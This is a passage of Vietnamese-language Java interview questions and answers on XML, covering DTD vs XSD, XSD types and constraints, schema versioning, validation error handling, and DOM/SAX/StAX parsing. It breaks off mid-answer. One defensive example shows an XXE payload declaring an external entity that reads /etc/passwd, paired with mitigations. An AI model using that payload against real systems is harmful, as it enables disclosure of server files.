+          Cả DTD và XSD đều định nghĩa quy tắc hợp lệ cho XML, nhưng **XSD** là chuẩn hiện đại viết bằng XML có hỗ trợ đầy đủ **namespace, kiểu dữ liệu mạnh và ràng buộc giá trị**, trong khi **DTD** dùng cú pháp cổ điển, yếu về kiểu dữ liệu và tiềm ẩn rủi ro bảo mật nghiêm trọng như **XXE và Entity Expansion (DoS)**.
+
+          **2. Bảng so sánh DTD vs XSD**
+          | Tiêu chí | DTD (Document Type Definition) | XSD (XML Schema Definition) |
+          | :--- | :--- | :--- |
+          | **Cú pháp & Mở rộng** | Cú pháp SGML riêng (`<!ELEMENT ...>`), không phải XML | Viết bằng XML chuẩn, dễ phân tích/kế thừa/sinh code (JAXB) |
+          | **Namespace & Kiểu dữ liệu** | Không hỗ trợ namespace thực sự; gần như chỉ có chuỗi (`#PCDATA`) | Hỗ trợ đầy đủ `targetNamespace`, `xs:decimal`, `xs:dateTime`, `pattern`... |
+          | **Rủi ro bảo mật** | Cho phép `<!ENTITY ...>` nội tuyến hoặc trỏ ngoài $\rightarrow$ nguy cơ **XXE / Billion Laughs** | Không định nghĩa entity; có thể **tắt hoàn toàn DTD** khi chỉ validate bằng XSD |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <!-- Rủi ro trên DTD khi cho phép <!DOCTYPE>: kẻ tấn công khai báo thực thể ngoài ngay trong XML gửi lên -->
+          <!DOCTYPE order [ <!ENTITY secret SYSTEM "file:///etc/passwd"> ]>
+          <!-- Với XSD: Ta tắt DTD (disallow-doctype-decl=true) và chỉ nạp XSD tin cậy qua SchemaFactory -->
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lưu ý khi dùng `SchemaFactory` với XSD:** Dù không dùng DTD, bản thân file XSD vẫn có thể chứa `<xs:import schemaLocation="http://..."/>`, nên trên môi trường thực tế vẫn phải tắt truy cập mạng ngoài (`ACCESS_EXTERNAL_SCHEMA = ""`) và chỉ nạp XSD nội bộ.
+          - **Tài liệu đối tác bắt buộc nhận DTD cũ (như một số chuẩn xuất bản/cổ điển):** Nếu không thể tắt DTD, phải tắt riêng external entities và bật `FEATURE_SECURE_PROCESSING` kèm `EntityResolver` whitelist nghiêm ngặt.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi thiết kế XSD, bạn sẽ sử dụng simple type và complex type cho những loại dữ liệu nào?"
+        knowledge: "Phân biệt hai khái niệm kiểu trong XSD: `xs:simpleType` mô tả giá trị nguyên thủy chỉ chứa văn bản (không có phần tử con và không có thuộc tính, thường dùng cho giá trị phần tử lá hoặc thuộc tính); `xs:complexType` mô tả phần tử có phần tử con, thuộc tính hoặc nội dung hỗn hợp (`mixed`)."
+        answer: |
+          **1. Trả lời trực diện**
+          Trong XSD, ta dùng **`xs:simpleType`** cho các giá trị chỉ gồm **văn bản thuần túy** (không có phần tử con, không có thuộc tính — dùng cho phần tử lá hoặc giá trị thuộc tính), và dùng **`xs:complexType`** cho mọi phần tử có **phần tử con, có thuộc tính hoặc nội dung hỗn hợp (`mixed`)**.
+
+          **2. Bảng phân biệt `simpleType` vs `complexType`**
+          | Kiểu XSD | Chứa phần tử con? | Chứa thuộc tính? | Trường hợp sử dụng điển hình |
+          | :--- | :--- | :--- | :--- |
+          | **`xs:simpleType`** | Không | Không | Mã tiền tệ (`VND`, `USD`), số điện thoại theo regex, giá trị của `xs:attribute` |
+          | **`xs:complexType` (Complex Content)** | Có | Có thể | Thẻ `<Order>`, `<Item>` chứa nhiều thẻ con |
+          | **`xs:complexType` (`xs:simpleContent`)** | Không (chỉ text) | **Có** | Thẻ `<Price currency="VND">150000</Price>` vừa có giá trị text vừa có thuộc tính |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <xs:simpleType name="CurrencyCode">
+            <xs:restriction base="xs:string"><xs:pattern value="[A-Z]{3}"/></xs:restriction>
+          </xs:simpleType>
+          <xs:complexType name="MoneyType">
+            <xs:simpleContent>
+              <xs:extension base="xs:decimal">
+                <xs:attribute name="currency" type="CurrencyCode" use="required"/>
+              </xs:extension>
+            </xs:simpleContent>
+          </xs:complexType>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy kinh điển:** Rất nhiều người nghĩ `<Price currency="VND">150000</Price>` không có thẻ con nên dùng `xs:simpleType` — thực tế vì có thuộc tính `currency`, bắt buộc phải dùng **`xs:complexType` bọc `<xs:simpleContent>`**!
+          - **Thuộc tính (`xs:attribute`) luôn có kiểu là `simpleType`:** Không bao giờ gán một `complexType` làm kiểu cho `xs:attribute`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ mô tả cách ràng buộc kiểu dữ liệu, giá trị cho phép và số lần xuất hiện của phần tử bằng XSD ra sao?"
+        knowledge: "Các công cụ ràng buộc của XSD: chọn built-in types (`xs:string`, `xs:decimal`, `xs:dateTime`), dẫn xuất `xs:restriction` với các facet (`pattern`, `enumeration`, `minLength`, `maxInclusive`, `totalDigits`) để thu hẹp miền giá trị, và dùng `minOccurs`/`maxOccurs` cùng `use=\"required\"|\"optional\"` cho số lần xuất hiện."
+        answer: |
+          **1. Trả lời trực diện**
+          XSD kiểm soát tính hợp lệ dữ liệu bằng 3 công cụ: **built-in types** (`xs:decimal`, `xs:dateTime`), **ràng buộc giá trị qua `xs:restriction` và các facet** (`pattern`, `enumeration`, `minInclusive`), và **số lần xuất hiện** bằng `minOccurs`/`maxOccurs` (cho element) hoặc `use` (cho attribute).
+
+          **2. Các nhóm ràng buộc chính trong XSD**
+          - **Kiểu dữ liệu có sẵn:** Chọn đúng kiểu ngữ nghĩa như `xs:decimal` (tiền tệ chính xác), `xs:integer`, `xs:boolean`, `xs:date` / `xs:dateTime` (ISO 8601).
+          - **Thu hẹp miền giá trị (`xs:restriction` + facets):**
+            - Chuỗi: `minLength`, `maxLength`, `pattern` (regex), `enumeration` (tập giá trị cố định).
+            - Số học: `minInclusive`, `maxInclusive`, `totalDigits`, `fractionDigits`.
+          - **Số lần xuất hiện (Cardinality):**
+            - Trên `<xs:element>`: mặc định `minOccurs="1"` và `maxOccurs="1"` (bắt buộc đúng 1 lần); đặt `minOccurs="0"` cho tùy chọn, `maxOccurs="unbounded"` cho danh sách.
+            - Trên `<xs:attribute>`: mặc định `use="optional"`, đổi sang `use="required"` hoặc `use="prohibited"`.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <xs:element name="item" minOccurs="1" maxOccurs="unbounded"/>
+          <xs:simpleType name="OrderStatus">
+            <xs:restriction base="xs:string">
+              <xs:enumeration value="NEW"/>
+              <xs:enumeration value="PAID"/>
+            </xs:restriction>
+          </xs:simpleType>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy mặc định khác nhau của `element` vs `attribute`:** Nhiều người quên rằng `<xs:element>` mặc định là **bắt buộc** (`minOccurs="1"`), trong khi `<xs:attribute>` mặc định là **tùy chọn** (`use="optional"`).
+          - **Bẫy regex trong `xs:pattern`:** Regex của XSD mặc định neo cả chuỗi (implicit `^...$`), nên không cần (và không nên) viết `^` hay `$` như regex Java thông thường.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ cân nhắc ràng buộc thứ tự các phần tử trong XSD để cân bằng tính chặt chẽ và khả năng mở rộng như thế nào?"
+        knowledge: "Lựa chọn các nhóm mô hình nội dung (compositor) trong XSD: `xs:sequence` ép thứ tự cố định giúp streaming/sinh lớp dễ đoán nhưng nhạy cảm khi chèn phần tử sai vị trí; `xs:all` cho phép không ràng buộc thứ tự với giới hạn số lần xuất hiện; `xs:choice` biểu diễn nhánh thay thế; cùng `xs:any`/`xs:anyAttribute` kết hợp `processContents` để chừa điểm mở rộng."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta chọn bộ ghép nội dung (*compositor*) dựa trên nhu cầu tích hợp: **`xs:sequence`** khi cần thứ tự cố định dễ đọc stream và sinh lớp JAXB gọn; **`xs:all`** khi muốn linh hoạt thứ tự các trường không lặp; **`xs:choice`** cho nhánh loại trừ; và chừa **`xs:any`** ở cuối nếu cần mở rộng tương thích.
+
+          **2. Bảng so sánh các Compositor & Điểm mở rộng trong XSD**
+          | Thành phần XSD | Quy tắc thứ tự & Lặp | Đánh đổi (Chặt chẽ vs Mở rộng) |
+          | :--- | :--- | :--- |
+          | **`xs:sequence`** | Thứ tự **cố định**; hỗ trợ `maxOccurs="unbounded"` thoải mái | Phổ biến nhất, dễ sinh code; nhưng client gửi đảo thứ tự 2 thẻ là lỗi |
+          | **`xs:all`** | **Không bắt buộc thứ tự** | Rất linh hoạt cho XML viết tay, nhưng trong XSD 1.0 các phần tử con chỉ được `maxOccurs="1"` |
+          | **`xs:choice`** | Chỉ được chọn **1 trong các nhánh** | Rõ ràng cho cấu trúc đa hình (ví dụ `<cardPayment>` hoặc `<bankTransfer>`) |
+          | **`xs:any`** (`processContents="lax"`) | Chấp nhận phần tử mở rộng thêm ở cuối | Giúp **tương thích tiến (forward-compatible)** khi đối tác thêm trường mới |
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <xs:sequence>
+            <xs:element name="orderId" type="xs:string"/>
+            <xs:element name="amount" type="xs:decimal"/>
+            <xs:any namespace="##other" minOccurs="0" maxOccurs="unbounded" processContents="lax"/>
+          </xs:sequence>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy *Unique Particle Attribution (UPA)*:** Khi dùng `<xs:any>` ngay sau phần tử tùy chọn (`minOccurs="0"`) trong cùng một `xs:sequence`, trình validate XSD có thể báo lỗi nhập nhằng (*ambiguous content model*) nếu cả hai đều khớp cùng namespace — cần tách vào một thẻ bọc `<extensions>` riêng hoặc dùng `namespace="##other"`.
+          - **Lưu ý `processContents`:** `strict` bắt buộc có XSD cho thẻ mở rộng, `skip` bỏ qua kiểm tra hoàn toàn, còn `lax` kiểm tra nếu tìm thấy XSD tương ứng và bỏ qua nếu không có.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Khi thêm trường mới vào tài liệu XML, bạn sẽ đánh giá tương thích với phiên bản schema và các client cũ ra sao?"
+        knowledge: "Nguyên tắc tiến hóa schema XML (forward/backward compatibility): thêm phần tử mới dạng tùy chọn (`minOccurs=\"0\"`) hoặc thuộc tính tùy chọn để giữ tương thích với dữ liệu cũ; phân tích tác động của việc đổi namespace hoặc thêm trường bắt buộc làm hỏng xác thực XSD nghiêm ngặt của client cũ để chọn chiến lược versioning phù hợp."
+        answer: |
+          **1. Trả lời trực diện**
+          Để đánh giá tương thích khi thêm trường mới, ta kiểm tra hai chiều: **Backward Compatibility** (schema mới có đọc được XML cũ không $\rightarrow$ trường mới phải `minOccurs="0"`) và **Forward Compatibility** (client cũ bật XSD nghiêm ngặt có từ chối XML mới chứa trường lạ không).
+
+          **2. Phân tích tác động theo hai kịch bản tiến hóa**
+          - **Thay đổi tương thích ngược (`Minor / Non-breaking`):** Thêm phần tử mới ở cuối `<xs:sequence>` với `minOccurs="0"` (hoặc `<xs:attribute use="optional">`) và giữ nguyên `targetNamespace`. Tài liệu XML cũ vẫn hợp lệ 100% trên schema mới.
+          - **Thay đổi phá vỡ hợp đồng (`Major / Breaking`):** Thêm trường bắt buộc (`minOccurs="1"`), đổi kiểu dữ liệu, đổi thứ tự thẻ trong `xs:sequence` hoặc xóa trường cũ -> bắt buộc **nâng phiên bản `targetNamespace`** (ví dụ `.../v1` $\rightarrow$ `.../v2`) hoặc hỗ trợ song song hai endpoint/adapter.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <!-- Tương thích ngược trên v1: thêm couponCode cuối sequence với minOccurs="0" -->
+          <xs:sequence>
+            <xs:element name="orderId" type="xs:string"/>
+            <xs:element name="amount" type="xs:decimal"/>
+            <xs:element name="couponCode" type="xs:string" minOccurs="0"/>
+          </xs:sequence>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy với `xs:sequence` của client cũ không dùng `xs:any`:** Dù server đánh dấu `couponCode` là `minOccurs="0"`, nếu đối tác vẫn dùng bản XSD `v1.0` cũ (chưa có `couponCode` và không có `xs:any`) để validate dữ liệu server gửi ra, đối tác sẽ báo lỗi schema! Cần triển khai lộ trình cập nhật schema cho người nhận trước hoặc dùng điểm mở rộng `<extensions>`.
+          - **Kiểm tra JAXB khi thêm trường:** Thêm trường mới cuối class/XSD không ảnh hưởng unmarshal XML cũ nếu giá trị mặc định trong Java là `null` an toàn.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ phân biệt kiểm tra cấu trúc theo XSD với xác minh các quy tắc nghiệp vụ vượt ngoài khả năng schema như thế nào?"
+        knowledge: "Giới hạn biểu diễn của XSD 1.0 so với logic nghiệp vụ ứng dụng: XSD giỏi kiểm tra cấu trúc cây, kiểu cơ bản và ràng buộc cục bộ, nhưng khó diễn đạt ràng buộc phụ thuộc chéo giữa nhiều trường (ví dụ ngày kết thúc sau ngày bắt đầu, tổng chi tiết khớp hóa đơn) hoặc đối chiếu cơ sở dữ liệu; cần tách validation nghiệp vụ sang tầng Java sau bước validate XSD."
+        answer: |
+          **1. Trả lời trực diện**
+          **XSD** đảm nhiệm kiểm tra **cấu trúc cây, kiểu dữ liệu, định dạng và ràng buộc cục bộ trên từng trường** (tầng cú pháp/hợp đồng), còn **ứng dụng Java** đảm nhiệm các **quy tắc nghiệp vụ phụ thuộc chéo giữa nhiều trường** hoặc cần đối chiếu dữ liệu bên ngoài (tầng ngữ nghĩa/nghiệp vụ).
+
+          **2. Bảng phân chia phạm vi Validate (XSD 1.0 vs Java Business Rules)**
+          | Loại kiểm tra | XSD 1.0 xử lý được? | Nên đặt ở đâu? | Ví dụ cụ thể |
+          | :--- | :--- | :--- | :--- |
+          | Đủ thẻ bắt buộc, đúng kiểu `xs:decimal`, khớp regex | **Rất tốt** | **XSD** | `amount` là số, `currency` gồm 3 chữ in hoa |
+          | Phụ thuộc chéo nhiều trường trong cùng XML | Không (hoặc rất hạn chế) | **Java** (hoặc XSD 1.1 `<xs:assert>` / Schematron) | `endDate >= startDate`, tổng các `<item>` bằng `<grandTotal>` |
+          | Đối chiếu trạng thái hệ thống / DB | **Không thể** | **Java Service** | Mã khách hàng có tồn tại và chưa bị khóa, tồn kho còn đủ |
+
+          **3. Ví dụ minh họa**
+          ```java
+          // Luồng 2 bước: (1) XSD lọc sớm XML hỏng cấu trúc -> (2) Java kiểm tra nghiệp vụ chéo
+          xsdValidator.validate(new StreamSource(xmlStream));
+          InvoiceDto dto = jaxbUnmarshaller.unmarshal(xmlStream);
+          businessValidator.verifyTotalsAndDates(dto); // Kiểm tra tổng dòng == grandTotal, endDate > startDate
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Giới hạn XSD mặc định trong JDK:** Bộ thư viện JAXP mặc định của JDK chuẩn chỉ hỗ trợ **XSD 1.0** (chưa có `<xs:assert>` của XSD 1.1 trừ khi thêm thư viện ngoài như Xerces 2.12+ / Saxon EE).
+          - **Lợi ích khi tách 2 tầng:** XSD chặn sớm rác/sai định dạng ngay ở cửa ngõ trước khi tốn CPU/DB chạy vào logic nghiệp vụ Java.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Khi tài liệu không hợp lệ theo XSD, bạn sẽ tạo thông báo lỗi có vị trí và nguyên nhân đủ rõ cho người dùng ra sao?"
+        knowledge: "Cơ chế thu thập lỗi xác thực bằng `Validator` và `ErrorHandler` tùy biến trong `javax.xml.validation`: trích xuất tọa độ dòng/cột (`SAXParseException.getLineNumber()`, `getColumnNumber()`), phân loại `warning`/`error`/`fatalError` và gom toàn bộ danh sách vi phạm trước khi chuyển sang thông điệp thân thiện thay vì dừng ở ngoại lệ đầu tiên."
+        answer: |
+          **1. Trả lời trực diện**
+          Mặc định `Validator.validate()` ném ngoại lệ ngay ở **lỗi đầu tiên** với thông báo kỹ thuật khó hiểu. Để báo lỗi đầy đủ, ta gắn một **`ErrorHandler` tùy biến** thu thập toàn bộ `SAXParseException` kèm **`getLineNumber()` / `getColumnNumber()`**, rồi ánh xạ thành danh sách lỗi dễ hiểu cho người dùng.
+
+          **2. Cơ chế thu thập nhiều lỗi với `ErrorHandler`**
+          - **Gắn `ErrorHandler` vào `Validator`:** Ghi đè 3 phương thức `warning`, `error`, `fatalError`.
+          - **Không ném ngoại lệ ngay trong `error()`:** Chỉ ghi nhận `SAXParseException` vào `List<ValidationIssue>` (chứa dòng, cột, thông báo kỹ thuật gốc); riêng `fatalError()` (sai cú pháp well-formed) thường bắt buộc dừng vì không thể đọc tiếp.
+          - **Ánh xạ thông điệp an toàn:** Phân tích mã lỗi chuẩn (ví dụ `cvc-datatype-valid`, `cvc-complex-type.2.4.a`) hoặc tên thẻ bị lỗi để trả về thông báo rõ vị trí dòng/cột cho đối tác sửa 1 lần hết toàn bộ lỗi.
+
+          **3. Ví dụ minh họa**
+          ```java
+          List<String> errors = new ArrayList<>();
+          validator.setErrorHandler(new ErrorHandler() {
+              public void warning(SAXParseException e) {}
+              public void error(SAXParseException e) {
+                  errors.add("Dòng " + e.getLineNumber() + ", cột " + e.getColumnNumber() + ": " + e.getMessage());
+              }
+              public void fatalError(SAXParseException e) throws SAXException { throw e; }
+          });
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Giới hạn `lineNumber = -1`:** Nếu validate trên `DOMSource` (đã parse vào cây DOM trong RAM trước đó), thông tin số dòng/cột văn bản gốc đã bị mất nên `getLineNumber()` trả về `-1`! Muốn có số dòng/cột chính xác, hãy validate trực tiếp trên **`StreamSource`** hoặc **`SAXSource`**.
+          - **Tránh lộ cấu trúc nội bộ không cần thiết:** Khi trả lỗi cho client công khai, cân nhắc giới hạn số lỗi tối đa trả về (ví dụ top 20 lỗi) để tránh phình response.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: "Đọc XML với DOM và mô hình sự kiện SAX"
+    questions:
+      - index: 0
+        question: "Bạn sẽ chọn DOM, SAX hay StAX để đọc XML dựa trên kích thước tài liệu, bộ nhớ và kiểu truy cập dữ liệu như thế nào?"
+        knowledge: "Ma trận đánh đổi ba mô hình parser chuẩn trong JDK: DOM nạp toàn bộ cây nút vào RAM cho phép truy cập ngẫu nhiên, sửa đổi và chạy XPath/XSLT trực tiếp (hợp tệp nhỏ/vừa); SAX đẩy sự kiện một chiều tốn ít RAM nhưng khó giữ ngữ cảnh sâu; StAX cho phép ứng dụng chủ động kéo sự kiện một chiều với bộ nhớ thấp và luồng điều khiển tự nhiên."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta chọn **DOM** cho tệp nhỏ/vừa cần truy cập ngẫu nhiên, sửa đổi cây hoặc chạy XPath; chọn **StAX** cho tệp lớn cần stream ít RAM nhưng code dễ đọc/dừng sớm; và chỉ chọn **SAX** khi cần tốc độ stream tối đa theo kiến trúc callback phản ứng hoặc xử lý tệp rất lớn với bộ nhớ cực nhỏ.
+
+          **2. Bảng so sánh DOM vs SAX vs StAX**
+          | Tiêu chí | DOM | SAX (Push) | StAX (Pull) |
+          | :--- | :--- | :--- | :--- |
+          | **Tiêu thụ bộ nhớ (RAM)** | **Rất cao** (nạp cả cây vào heap, gấp 4–10x kích thước file) | **Cực thấp** (`O(1)` theo độ sâu) | **Cực thấp** (`O(1)` theo độ sâu) |
+          | **Kiểu truy cập & Điều khiển** | Ngẫu nhiên hai chiều, đọc & ghi sửa tại chỗ | Đọc 1 chiều, parser đẩy callback (`DefaultHandler`) | Đọc/Ghi 1 chiều, ứng dụng chủ động kéo (`next()`) |
+          | **Hỗ trợ XPath / Dừng sớm** | Hỗ trợ XPath trực tiếp; không dừng sớm khi đọc | Không hỗ trợ XPath; dừng sớm khó | Không hỗ trợ XPath toàn cục; **dừng sớm cực dễ** |
+
+          **3. Ví dụ minh họa**
+          ```text
+          - Config XML 50 KB cần chạy XPath & sửa node: Dùng DOM.
+          - Feed sản phẩm 500 MB cần đọc từng <product> đưa vào DB hoặc dừng ở bản ghi lỗi: Dùng StAX (`XMLStreamReader`).
+          - Luồng sự kiện thuần đọc một lượt cực nhanh: Có thể dùng SAX hoặc StAX.
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lưu ý Thread-safety:** Các `DocumentBuilder`, `SAXParser`, `XMLStreamReader` là **không thread-safe** — chỉ tái sử dụng `Factory` (hoặc tạo instance mới cho mỗi luồng/request), không chia sẻ chung một parser instance giữa nhiều request đồng thời.
+          - **Kết hợp StAX + JAXB cho tệp lớn:** Với tệp XML hàng trăm MB chứa danh sách lặp `<order>`, có thể dùng StAX nhảy tới từng thẻ `<order>` rồi giao đúng nhánh nhỏ đó cho JAXB unmarshal để vừa nhẹ RAM vừa sạch code!
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ giải thích cây DOM phù hợp với việc điều hướng và chỉnh sửa nhiều vị trí trong tài liệu bằng những đặc điểm nào?"
+        knowledge: "Đặc điểm cấu trúc cây bộ nhớ của `org.w3c.dom.Document`: mọi phần tử, thuộc tính và nút văn bản đều tồn tại đồng thời trong heap với liên kết cha–con–anh em hai chiều, cho phép nhảy tới bất kỳ nhánh nào, đối chiếu dữ liệu chéo giữa các phần tử và thêm/xóa/sửa nút tại chỗ trước khi tuần tự hóa lại."
+        answer: |
+          **1. Trả lời trực diện**
+          Cây DOM (`org.w3c.dom.Document`) giữ **toàn bộ cấu trúc tài liệu đồng thời trong RAM** với các con trỏ liên kết hai chiều (`parent`, `children`, `previousSibling`, `nextSibling`), nhờ đó ứng dụng có thể nhảy tới bất kỳ vị trí nào, đối chiếu chéo dữ liệu và thêm/xóa/sửa nút trực tiếp trước khi ghi lại.
+
+          **2. Đặc điểm giúp DOM vượt trội cho bài toán điều hướng & chỉnh sửa**
+          - **Truy cập ngẫu nhiên nhiều lượt:** Đọc giá trị ở cuối tài liệu (như `<FooterTotal>`) rồi quay ngược lên kiểm tra hoặc cập nhật nút ở đầu tài liệu (`<HeaderSummary>`), điều mà SAX/StAX một lượt không làm được.
+          - **Thao tác biến đổi cây tại chỗ:** Hỗ trợ đầy đủ `appendChild`, `insertBefore`, `removeChild`, `setAttribute` và `setTextContent`.
+          - **Tương thích hệ sinh thái:** Truyền `DOMSource` trực tiếp vào `XPath`, `XSLT Transformer` hoặc ký/kiểm tra chữ ký số XMLDSig vốn cần tham chiếu chéo nhiều phần của tài liệu.
+
+          **3. Ví dụ minh họa**
+          ```java
+          Element root = doc.getDocumentElement();
+          Element status = (Element) doc.getElementsByTagNameNS("urn:ord", "Status").item(0);
+          status.setTextContent("VERIFIED"); // Sửa trực tiếp tại chỗ
+          Element audit = doc.createElementNS("urn:ord", "VerifiedAt");
+          audit.setTextContent("2026-11-29T10:00:00Z");
+          root.appendChild(audit); // Thêm nút mới vào gốc
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy `NodeList` "sống" (Live NodeList) trong DOM:** `getElementsByTagName(...)` trả về một `NodeList` cập nhật động theo cây DOM! Nếu bạn lặp từ `i = 0` đến `list.getLength()` rồi xóa nút ngay bên trong vòng lặp, chỉ số sẽ bị trượt và bỏ sót nút — luôn phải duyệt ngược hoặc sao chép sang `List<Node>` trước khi xóa.
+          - **Di chuyển nút giữa hai `Document` khác nhau:** Không thể gọi `doc1.appendChild(nodeFromDoc2)` trực tiếp (sẽ ném `WRONG_DOCUMENT_ERR`); phải gọi `doc1.importNode(nodeFromDoc2, true)` trước.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Khi xử lý XML rất lớn bằng DOM, bạn sẽ xác định nguy cơ bộ nhớ và những lựa chọn thay thế ra sao?"
+        knowledge: "Chi phí bộ nhớ của DOM (cây đối tượng DOM thường chiếm gấp nhiều lần kích thước tệp XML gốc trên đĩa) dẫn tới nguy cơ `OutOfMemoryError` hoặc áp lực GC nặng với tệp hàng trăm MB; giải pháp thay thế là chuyển sang mô hình streaming một lượt như StAX hoặc SAX (hoặc kết hợp tách từng phần tử con độc lập để xử lý)."
+        answer: |
+          **1. Trả lời trực diện**
+          Cây DOM thường ngốn lượng heap gấp **5–10 lần kích thước file XML trên đĩa** (do mỗi thẻ, thuộc tính, text node đều cấp phát object Java và con trỏ liên kết). Với tệp lớn hàng trăm MB, DOM dễ gây **Full GC kéo dài hoặc `OutOfMemoryError`**; giải pháp thay thế là chuyển sang **StAX/SAX streaming** hoặc **chia lô xử lý từng phần tử con**.
+
+          **2. Phân tích rủi ro bộ nhớ & các phương án thay thế**
+          - **Tính toán nhanh chi phí DOM:** Một file XML `200 MB` nạp bằng `DocumentBuilder` có thể chiếm `1.0–1.8 GB` Heap; chỉ cần 2–3 request đồng thời là container JVM 2 GB sập ngay lập tức.
+          - **Phương án 1 — StAX/SAX thuần:** Đọc tuần tự từng bản ghi, xử lý/ghi xuống DB theo batch (ví dụ mỗi 500 bản ghi) rồi để GC thu hồi ngay, bộ nhớ heap giữ phẳng ở mức vài MB.
+          - **Phương án 2 — Hybrid StAX + JAXB (Fragment Streaming):** Dùng `XMLStreamReader` lướt qua file lớn cho đến khi gặp thẻ lặp `<Order>`, rồi gọi `unmarshaller.unmarshal(streamReader, Order.class)` chỉ map đúng 1 `<Order>` nhỏ vào RAM tại một thời điểm!
+
+          **3. Ví dụ minh họa (Hybrid StAX + JAXB cho XML hàng trăm MB)**
+          ```java
+          while (reader.hasNext()) {
+              if (reader.next() == XMLStreamConstants.START_ELEMENT && "Order".equals(reader.getLocalName())) {
+                  Order order = unmarshaller.unmarshal(reader, Order.class).getValue();
+                  batchBuffer.add(order); // Xử lý từng lô rồi xả RAM
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy giữ lại toàn bộ kết quả trong `List<Order>`:** Dùng StAX đọc rất ít RAM nhưng lại nhét hết `1.000.000` đối tượng `Order` đã parse vào `ArrayList` trước khi xử lý thì vẫn OOM như thường — bắt buộc phải xử lý/flush theo từng batch nhỏ.
+          - **Cần giới hạn kích thước đầu vào ngay tầng HTTP/Upload:** Dù dùng streaming, vẫn phải đặt giới hạn dung lượng và timeout để chống tấn công làm cạn CPU/I/O.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ thiết kế một SAX handler để tích lũy dữ liệu của một phần tử qua các sự kiện bắt đầu, ký tự và kết thúc như thế nào?"
+        knowledge: "Mẫu máy trạng thái trong `DefaultHandler` của SAX: đặt cờ hoặc mở `StringBuilder` đệm trong `startElement` khi gặp thẻ mục tiêu, tích lũy văn bản trong `characters`, và hoàn tất/gán dữ liệu vào đối tượng miền trong `endElement` rồi đặt lại bộ đệm trước khi rời thẻ."
+        answer: |
+          **1. Trả lời trực diện**
+          Vì SAX hoạt động theo cơ chế đẩy sự kiện (*push*), ta thiết kế `DefaultHandler` như một **máy trạng thái nhỏ**: khởi tạo/xóa sạch `StringBuilder` ở **`startElement`**, nối chuỗi ở **`characters`**, và chốt giá trị vào đối tượng đích ở **`endElement`**.
+
+          **2. Vòng đời 3 sự kiện chuẩn trong `DefaultHandler`**
+          - **`startElement(uri, localName, qName, attributes)`:** Khi gặp thẻ cha (như `item`), tạo mới đối tượng `ItemDto`; khi gặp thẻ lá cần đọc văn bản (`price`), bật cờ/xóa sạch `textBuffer.setLength(0)` và đọc luôn các thuộc tính từ `attributes`.
+          - **`characters(char[] ch, int start, int length)`:** Chỉ nối phần văn bản vào `textBuffer.append(ch, start, length)` khi đang đứng trong thẻ cần lấy (tránh rác từ khoảng trắng giữa các thẻ).
+          - **`endElement(uri, localName, qName)`:** Lấy `textBuffer.toString().trim()` gán vào trường tương ứng của `ItemDto` (hoặc đẩy `ItemDto` hoàn chỉnh vào danh sách/hàm xử lý khi đóng thẻ `item`) rồi reset trạng thái.
+
+          **3. Ví dụ minh họa**
+          ```java
+          private final StringBuilder buf = new StringBuilder();
+          private boolean readingPrice = false;
+          public void startElement(String u, String ln, String qn, Attributes a) {
+              if ("price".equals(ln)) { buf.setLength(0); readingPrice = true; }
+          }
+          public void characters(char[] ch, int s, int l) { if (readingPrice) buf.append(ch, s, l); }
+          public void endElement(String u, String ln, String qn) {
+              if ("price".equals(ln)) { currentItem.setPrice(new BigDecimal(buf.toString().trim())); readingPrice = false; }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy đọc thuộc tính ở `endElement`:** Tham số `Attributes` chỉ được truyền vào **`startElement`** (nó không tồn tại ở `endElement`, và đối tượng `Attributes` chỉ hợp lệ ngay trong lời gọi `startElement` đó) — phải trích xuất thuộc tính ngay tại `startElement`.
+          - **Quên `buf.setLength(0)`:** Nếu không reset buffer trước khi đọc thẻ mới, dữ liệu từ thẻ trước hoặc khoảng trắng xuống dòng ngoài thẻ sẽ bị dính sang thẻ sau.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Vì sao callback chứa ký tự trong SAX có thể chia nội dung văn bản thành nhiều lần và bạn sẽ ghép dữ liệu đúng ra sao?"
+        knowledge: "Quy ước gọi lại của SAX `characters(char[] ch, int start, int length)`: parser có quyền chia một đoạn văn bản liên tục thành nhiều lần gọi (do ranh giới buffer đọc, thực thể ký tự hoặc khối CDATA), vì vậy không được ghi đè biến chuỗi trong `characters` mà phải nối (`append(ch, start, length)`) vào `StringBuilder` cho đến khi gặp `endElement`."
+        answer: |
+          **1. Trả lời trực diện**
